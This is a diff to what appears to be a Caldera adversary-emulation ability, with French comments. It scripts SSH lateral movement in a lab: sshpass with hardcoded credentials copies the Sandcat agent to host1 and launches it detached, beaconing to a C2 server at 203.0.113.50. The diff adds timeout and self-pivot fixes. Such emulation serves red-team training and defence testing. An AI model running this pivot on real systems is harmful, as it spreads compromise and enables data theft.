@@ -2,9 +2,21 @@
 # Depuis la victime host4, l'attaquant pivote vers un autre poste du réseau
 # entreprise (host1, 10.0.10.10) avec des identifiants « volés » (labuser) :
 #   1. transfert du binaire Sandcat via scp (T1570 Lateral Tool Transfer) ;
-#   2. lancement de l'agent détaché (setsid/nohup) sur la cible.
+#   2. lancement de l'agent détaché sur la cible : setsid + nohup ET
+#      redirections complètes (stdout/stderr vers un fichier, stdin </dev/null)
+#      + ssh -n, afin que le process distant ne retienne pas le canal SSH ;
+#      sans cela, ssh ne rend jamais la main et gocat coupe au bout du timeout
+#      (le pivot réussit quand même, mais le lien est marqué en échec 124).
+# timeout: étendu à 180 s (défaut gocat = 60 s). Le pivot additionne un scp de
+# ~6 Mo (binaire Sandcat), un ssh, puis un sleep 2, ce qui peut dépasser 60 s
+# sur un réseau chargé par le bruit légitime : sans cette rallonge, la
+# commande distante aboutit malgré tout (agent pivoté bien créé), mais gocat
+# tue le process parent et marque le lien en timeout 124.
 # => un SECOND agent Sandcat s'enregistre auprès du C2 : la compromission se
 #    propage et la collecte/exfiltration peut être relancée depuis host1.
+# Garde-fou : le second agent (sur host1) rejoue la même chaîne ; comme la cible
+# est host1, il détecterait un pivot vers lui-même. On l'évite donc si l'hôte
+# courant EST déjà host1 (pas d'auto-pivot, pas de propagation en boucle).
 # NB : commande sur UNE seule ligne (Caldera supprime les sauts de ligne).
 - id: 5bc3c91e-b2db-4df9-a4cc-0caddab9feb5
   name: Mouvement latéral SSH vers host1
@@ -16,5 +28,6 @@
   platforms:
     linux:
       sh:
+        timeout: 180
         command: |-
-          sshpass -p 'labpass' scp -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5 /tmp/sandcat labuser@10.0.10.10:/tmp/sandcat 2>&1 && sshpass -p 'labpass' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5 labuser@10.0.10.10 'chmod +x /tmp/sandcat && setsid nohup /tmp/sandcat -server http://203.0.113.50:8888 -group red > /tmp/sandcat.log 2>&1 & sleep 3; echo "pivot ok : second agent Sandcat lance sur $(hostname)"' 2>&1 || echo "mouvement lateral : echec du pivot SSH/scp"
+          if [ "$(hostname)" = "host1" ]; then echo "deja sur host1 (cible du pivot) : auto-pivot ignore"; else sshpass -p 'labpass' scp -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5 /tmp/sandcat labuser@10.0.10.10:/tmp/sandcat 2>&1 && sshpass -p 'labpass' ssh -n -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5 labuser@10.0.10.10 'chmod +x /tmp/sandcat && setsid nohup /tmp/sandcat -server http://203.0.113.50:8888 -group red >/tmp/sandcat.log 2>&1 </dev/null & sleep 2; echo "pivot ok : second agent Sandcat lance sur $(hostname)"' 2>&1 || echo "mouvement lateral : echec du pivot SSH/scp"; fi
